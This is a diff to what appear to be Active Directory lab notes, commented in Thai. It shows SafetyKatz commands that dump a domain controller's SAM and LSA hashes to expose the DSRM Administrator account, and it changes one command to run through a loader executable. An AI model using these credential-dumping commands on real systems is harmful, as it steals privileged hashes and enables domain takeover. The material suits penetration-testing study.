@@ -20,7 +20,7 @@
 
 ```powershell
 # dump local SAM ของ DC → จะเห็น hash ของ DSRM Administrator
-SafetyKatz.exe "token::elevate" "lsadump::sam"
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "token::elevate" "lsadump::sam"
 
 # เปรียบเทียบกับ domain account เพื่อแยกว่าอันไหนคือ DSRM
 SafetyKatz.exe "lsadump::lsa /patch"
